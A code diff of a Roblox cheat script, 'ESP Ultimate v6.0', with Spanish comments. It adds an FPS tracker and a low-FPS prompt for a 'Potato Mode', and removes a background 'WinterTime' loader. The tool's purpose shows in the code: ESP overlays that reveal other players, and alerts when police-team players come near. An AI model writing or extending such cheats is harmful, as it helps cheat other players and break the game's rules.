+-- 📊 FPS TRACKER
+-- ============================================================================
+local lastFPSUpdate = tick()
+local frameCount = 0
+
+Connections["FPS"] = RunService.RenderStepped:Connect(function()
+	frameCount = frameCount + 1
+	local now = tick()
+	if now - lastFPSUpdate >= 1 then
+		State.FPS = frameCount
+		frameCount = 0
+		lastFPSUpdate = now
+
+		if FPSLabel then
+			local color = Color3.fromRGB(100, 255, 100)
+			if State.FPS < 30 then color = Color3.fromRGB(255, 100, 100)
+			elseif State.FPS < 60 then color = Color3.fromRGB(255, 200, 80) end
+
+			FPSLabel.Text = "FPS: " .. State.FPS .. " | Mode: " .. State.Settings.PerformanceMode
+			FPSLabel.TextColor3 = color
+		end
+
+		-- 🚨 AUTO-DETECTOR DE FPS BAJOS
+		if State.Settings.AutoFPSDetector and State.FPS < 25 and not State.LowFPSWarned and not State.PotatoModeActive then
+			State.LowFPSWarned = true
+			task.spawn(function()
+				mostrarNotificacionRendimiento(State.FPS)
+			end)
+		end
+
+		-- Auto-desactivar en lag extremo
+		if State.Settings.AutoDisableLag and State.FPS < 15 then
+			if State.Settings.SkeletonESP or State.Settings.Tracers or State.Settings.BoxESP then
+				State.Settings.SkeletonESP = false
+				State.Settings.Tracers = false
+				State.Settings.BoxESP = false
+				limpiarTodasLasLineas()
+				print("[ESPUlt] ⚠ FPS crítico! Desactivado Skeleton/Tracers/Box")
+			end
+		end
+
+		-- Reset warning si FPS mejora
+		if State.FPS > 45 then State.LowFPSWarned = false end
+	end
+end)
+
+-- ============================================================================
+-- 🚨 NOTIFICACIÓN DE RENDIMIENTO (con Sí/No)
+-- ============================================================================
+function mostrarNotificacionRendimiento(fpsActual)
+	if State.PotatoModeActive then return end
+
+	local perfNotif = crear("Frame", {
+		Parent = ScreenGui, Size = UDim2.new(0, 400, 0, 200),
+		Position = UDim2.new(0.5, -200, 0.5, -100),
+		BackgroundColor3 = Color3.fromRGB(20, 24, 36), BorderSizePixel = 0,
+		ClipsDescendants = true,
+	})
+	addCorner(perfNotif, 14)
+
+	local pStroke = Instance.new("UIStroke")
+	pStroke.Color = TH.AccOrange; pStroke.Thickness = 2; pStroke.Transparency = 0.15
+	pStroke.Parent = perfNotif
+
+	-- Header con ícono
+	local pHeader = crear("Frame", {
+		Parent = perfNotif, Size = UDim2.new(1, 0, 0, 50),
+		BackgroundColor3 = Color3.fromRGB(28, 32, 46), BorderSizePixel = 0,
+	})
+
+	crear("TextLabel", {
+		Parent = pHeader, Size = UDim2.new(0, 40, 0, 40), Position = UDim2.new(0, 10, 0.5, -20),
+		BackgroundTransparency = 1, Text = "⚡", TextColor3 = TH.AccOrange,
+		TextSize = 24, Font = Enum.Font.GothamBold,
+	})
+
+	crear("TextLabel", {
+		Parent = pHeader, Size = UDim2.new(1, -60, 0, 20), Position = UDim2.new(0, 55, 0, 8),
+		BackgroundTransparency = 1, Text = "⚠ Rendimiento Bajo Detectado",
+		TextColor3 = TH.AccOrange, TextSize = 14, Font = Enum.Font.GothamBold,
+		TextXAlignment = Enum.TextXAlignment.Left,
+	})
+
+	crear("TextLabel", {
+		Parent = pHeader, Size = UDim2.new(1, -60, 0, 16), Position = UDim2.new(0, 55, 0, 28),
+		BackgroundTransparency = 1, Text = "FPS actual: " .. fpsActual,
+		TextColor3 = TH.TextDim, TextSize = 11, Font = Enum.Font.Gotham,
+		TextXAlignment = Enum.TextXAlignment.Left,
+	})
+
+	-- Descripción
+	crear("TextLabel", {
+		Parent = perfNotif, Size = UDim2.new(1, -24, 0, 60),
+		Position = UDim2.new(0, 12, 0, 60),
+		BackgroundTransparency = 1,
+		Text = "Tus FPS están muy bajos. ¿Quieres activar Modo Potato?\n\nEsto bajará la calidad gráfica del juego (sombras, fog, partículas) SIN afectar el ESP. Recuperarás muchos FPS.",
+		TextColor3 = TH.Text, TextSize = 11, Font = Enum.Font.Gotham,
+		TextWrapped = true, TextYAlignment = Enum.TextYAlignment.Top,
+		TextXAlignment = Enum.TextXAlignment.Left,
+	})
+
+	-- Botones
+	local btnHolder = crear("Frame", {
+		Parent = perfNotif, Size = UDim2.new(1, -24, 0, 32),
+		Position = UDim2.new(0, 12, 1, -44),
+		BackgroundTransparency = 1,
+	})
+
+	local btnSi = crear("TextButton", {
+		Parent = btnHolder, Size = UDim2.new(0.5, -4, 1, 0), Position = UDim2.new(0, 0, 0, 0),
+		BackgroundColor3 = TH.AccGreen, BorderSizePixel = 0,
+		Text = "✅ SÍ, activar Modo Potato", TextColor3 = Color3.fromRGB(255, 255, 255),
+		TextSize = 11, Font = Enum.Font.GothamBold, AutoButtonColor = false,
+	})
+	addCorner(btnSi, 6)
+
+	local btnNo = crear("TextButton", {
+		Parent = btnHolder, Size = UDim2.new(0.5, -4, 1, 0), Position = UDim2.new(0.5, 4, 0, 0),
+		BackgroundColor3 = TH.TogOff, BorderSizePixel = 0,
+		Text = "❌ No, dejarlo así", TextColor3 = Color3.fromRGB(255, 255, 255),
+		TextSize = 11, Font = Enum.Font.GothamBold, AutoButtonColor = false,
+	})
+	addCorner(btnNo, 6)
+
+	-- Animación entrada
+	perfNotif.Size = UDim2.new(0, 0, 0, 0)
+	perfNotif.Position = UDim2.new(0.5, 0, 0.5, 0)
+	tw(perfNotif, 0.4, {
+		Size = UDim2.new(0, 400, 0, 200),
+		Position = UDim2.new(0.5, -200, 0.5, -100),
+	}, Enum.EasingStyle.Back)
+
+	local function cerrar()
+		tw(perfNotif, 0.3, {
+			Size = UDim2.new(0, 0, 0, 0),
+			Position = UDim2.new(0.5, 0, 0.5, 0),
+		}, Enum.EasingStyle.Back, Enum.EasingDirection.In)
+		task.wait(0.4); perfNotif:Destroy()
+	end
+
+	btnSi.MouseButton1Click:Connect(function()
+		activarModoPotato()
+		potatoBtn.Text = "✅ MODO POTATO ACTIVO (click para desactivar)"
+		cerrar()
+	end)
+
+	btnNo.MouseButton1Click:Connect(function()
+		State.LowFPSWarned = true
+		task.delay(60, function() State.LowFPSWarned = false end)
+		cerrar()
+	end)
+
+	-- Auto-cerrar después de 15 segundos
+	task.delay(15, function()
+		if perfNotif and perfNotif.Parent then cerrar() end
+	end)
+end
+
+-- ============================================================================
+-- ALERTAS
 -- ============================================================================
 local notifCounter = 0
 
 local function crearAlerta(authPlayer, teamData, distancia)
 	notifCounter = notifCounter + 1
 	local playerKey = tostring(authPlayer.UserId)
-
 	if State.ActiveNotifications[playerKey] then return end
-
-	print("[ESPUlt] ✅ Alerta: " .. authPlayer.Name .. " (" .. teamData.name .. ") a " .. math.floor(distancia) .. "s")
 
 	local notif = crear("Frame", {
 		Parent = NotifContainer, Size = UDim2.new(1, 0, 0, 82),
@@ -1021,10 +1329,6 @@ local function crearAlerta(authPlayer, teamData, distancia)
 		Parent = notif, Size = UDim2.new(0, 48, 0, 48), Position = UDim2.new(0, 22, 0.5, -24),
 		BackgroundColor3 = Color3.fromRGB(26, 32, 44), BorderSizePixel = 0,
 	}); addCorner(iconH, 10)
-
-	local iconStr = Instance.new("UIStroke")
-	iconStr.Color = teamData.color; iconStr.Thickness = 1.5; iconStr.Transparency = 0.3
-	iconStr.Parent = iconH
 
 	crear("TextLabel", {
 		Parent = iconH, Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = 1,
@@ -1068,14 +1372,6 @@ local function crearAlerta(authPlayer, teamData, distancia)
 	notif.Position = UDim2.new(1, 30, 0, 0); notif.BackgroundTransparency = 1
 	tw(notif, 0.5, {Position = UDim2.new(0, 0, 0, 0), BackgroundTransparency = 0}, Enum.EasingStyle.Quart)
 
-	task.spawn(function()
-		while notif and notif.Parent and State.Running do
-			tw(stroke, 0.8, {Transparency = 0.5}); task.wait(0.8)
-			if not notif or not notif.Parent then break end
-			tw(stroke, 0.8, {Transparency = 0.15}); task.wait(0.8)
-		end
-	end)
-
 	TweenService:Create(pb, TweenInfo.new(5, Enum.EasingStyle.Linear),
 		{Size = UDim2.new(0, 0, 1, 0)}):Play()
 
@@ -1098,9 +1394,7 @@ local function crearAlerta(authPlayer, teamData, distancia)
 	end)
 end
 
--- ============================================================================
 -- BOTONES TEST
--- ============================================================================
 local testCounter = 0
 local testTeams = {
 	{ color = Color3.fromRGB(0, 160, 255), cat = "authority", name = "Policía" },
@@ -1114,12 +1408,6 @@ testAlertBtn.MouseButton1Click:Connect(function()
 	crearAlerta({Name = "TEST_" .. team.name, UserId = 900000 + testCounter}, team, 42)
 end)
 
-testSoundBtn.MouseButton1Click:Connect(function()
-	testCounter = testCounter + 1
-	local team = testTeams[((testCounter - 1) % 3) + 1]
-	reproducirSonidoAlerta(team.name)
-end)
-
 -- ============================================================================
 -- DETECCIÓN
 -- ============================================================================
@@ -1127,7 +1415,6 @@ local function actualizarCategoria()
 	local d = getTeamData(LocalPlayer)
 	State.MyCategory = d and d.cat or nil
 	State.MyTeamName = LocalPlayer.Team and LocalPlayer.Team.Name or nil
-	print("[ESPUlt] Equipo: " .. (State.MyTeamName or "Ninguno") .. " → " .. (State.MyCategory or "null"))
 end
 
 local function detectarAutoridades()
@@ -1175,7 +1462,7 @@ local function detectarAutoridades()
 	DebugAuths.Text = "Autoridades totales: " .. totalAuths
 	DebugNear.Text = "En radio " .. State.Settings.DetectionRadius .. "s: " .. nearAuths
 	DebugStatus.Text = "Status: " .. statusText
-	DebugESPs.Text = "ESPs: " .. espCount .. " | WinterTime: 🧊 ON"
+	DebugESPs.Text = "ESPs: " .. espCount .. " | Potato: " .. (State.PotatoModeActive and "ON 🥔" or "OFF")
 end
 
 local function repararESPs()
@@ -1213,9 +1500,7 @@ local function repararESPs()
 	end
 end
 
--- ============================================================================
 -- EVENTOS
--- ============================================================================
 local function conectarPlayer(player)
 	if player == LocalPlayer then return end
 	local c1 = player.CharacterAdded:Connect(function()
@@ -1242,8 +1527,7 @@ end)
 
 Connections["MT"] = LocalPlayer:GetPropertyChangedSignal("Team"):Connect(function()
 	if not State.Running then return end
-	actualizarCategoria()
-	State.LastNotified = {}
+	actualizarCategoria(); State.LastNotified = {}
 end)
 
 Connections["MC"] = LocalPlayer.CharacterAdded:Connect(function()
@@ -1253,21 +1537,27 @@ end)
 actualizarCategoria()
 for _, p in ipairs(Players:GetPlayers()) do conectarPlayer(p) end
 
+-- 🆕 Loops con rate según performance mode
 task.spawn(function()
-	while State.Running do pcall(repararESPs); task.wait(1.5) end
+	while State.Running do
+		pcall(repararESPs)
+		local perfMode = PERF_MODES[State.Settings.PerformanceMode]
+		task.wait(perfMode.updateRate)
+	end
 end)
 
 task.spawn(function()
-	while State.Running do pcall(detectarAutoridades); task.wait(1) end
+	while State.Running do
+		pcall(detectarAutoridades)
+		task.wait(1)
+	end
 end)
 
--- ============================================================================
 -- WELCOME
--- ============================================================================
 task.wait(0.5)
 local Welcome = crear("Frame", {
-	Parent = ScreenGui, Size = UDim2.new(0, 420, 0, 150),
-	Position = UDim2.new(0.5, -210, 0.5, -75),
+	Parent = ScreenGui, Size = UDim2.new(0, 420, 0, 140),
+	Position = UDim2.new(0.5, -210, 0.5, -70),
 	BackgroundColor3 = Color3.fromRGB(16, 20, 30), BorderSizePixel = 0, ClipsDescendants = true,
 })
 addCorner(Welcome, 14)
@@ -1284,13 +1574,13 @@ wGrad.Rotation = 135; wGrad.Parent = Welcome
 
 crear("TextLabel", {
 	Parent = Welcome, Size = UDim2.new(0, 60, 0, 40), Position = UDim2.new(0.5, -30, 0, 12),
-	BackgroundTransparency = 1, Text = "👁🧊", TextSize = 30, Font = Enum.Font.GothamBold,
+	BackgroundTransparency = 1, Text = "⚡", TextSize = 34, Font = Enum.Font.GothamBold,
 })
 
 crear("TextLabel", {
 	Parent = Welcome, Size = UDim2.new(1, 0, 0, 22), Position = UDim2.new(0, 0, 0, 56),
-	BackgroundTransparency = 1, Text = "ESP + WINTERTIME LOADER",
-	TextColor3 = TH.Accent, TextSize = 15, Font = Enum.Font.GothamBold,
+	BackgroundTransparency = 1, Text = "ESP ULTIMATE v6.0 · PERFORMANCE",
+	TextColor3 = TH.Accent, TextSize = 14, Font = Enum.Font.GothamBold,
 })
 
 crear("TextLabel", {
@@ -1301,29 +1591,15 @@ crear("TextLabel", {
 
 crear("TextLabel", {
 	Parent = Welcome, Size = UDim2.new(1, 0, 0, 14), Position = UDim2.new(0, 0, 0, 100),
-	BackgroundTransparency = 1, Text = "🧊 Cargando WinterTime en segundo plano...",
+	BackgroundTransparency = 1, Text = "🎮 4 Modos · 🥔 Potato Mode · 📊 FPS Tracker",
 	TextColor3 = Color3.fromRGB(140, 148, 165), TextSize = 10, Font = Enum.Font.Gotham,
 })
-
-local wDecor = crear("Frame", {
-	Parent = Welcome, Size = UDim2.new(1, -40, 0, 3), Position = UDim2.new(0, 20, 1, -10),
-	BackgroundColor3 = Color3.fromRGB(255, 255, 255), BorderSizePixel = 0,
-}); addCorner(wDecor, 2)
-
-local wDecorGrad = Instance.new("UIGradient")
-wDecorGrad.Color = ColorSequence.new({
-	ColorSequenceKeypoint.new(0, Color3.fromRGB(0, 220, 0)),
-	ColorSequenceKeypoint.new(0.33, Color3.fromRGB(255, 220, 0)),
-	ColorSequenceKeypoint.new(0.66, Color3.fromRGB(0, 160, 255)),
-	ColorSequenceKeypoint.new(1, Color3.fromRGB(0, 30, 150)),
-})
-wDecorGrad.Parent = wDecor
 
 Welcome.Size = UDim2.new(0, 0, 0, 0); Welcome.Position = UDim2.new(0.5, 0, 0.5, 0)
 Welcome.BackgroundTransparency = 1
 tw(Welcome, 0.6, {
-	Size = UDim2.new(0, 420, 0, 150),
-	Position = UDim2.new(0.5, -210, 0.5, -75),
+	Size = UDim2.new(0, 420, 0, 140),
+	Position = UDim2.new(0.5, -210, 0.5, -70),
 	BackgroundTransparency = 0,
 }, Enum.EasingStyle.Back)
 
@@ -1334,7 +1610,7 @@ task.spawn(function()
 	end
 end)
 
-task.delay(5, function()
+task.delay(4, function()
 	if not Welcome or not Welcome.Parent then return end
 	tw(Welcome, 0.5, {
 		Size = UDim2.new(0, 0, 0, 0), Position = UDim2.new(0.5, 0, 0.5, 0),
@@ -1348,6 +1624,7 @@ task.delay(5, function()
 	task.wait(0.6); if Welcome then Welcome:Destroy() end
 end)
 
-print("  ✅ ESP + WinterTime cargados")
-print("  🧊 WinterTime en segundo plano")
-print("  🎯 By Hosito171")
+print("  ✅ v6.0 Performance cargado")
+print("  🎮 Modo activo: " .. State.Settings.PerformanceMode)
+print("  📊 FPS Counter activo")
+print("  🥔 Modo Potato disponible")
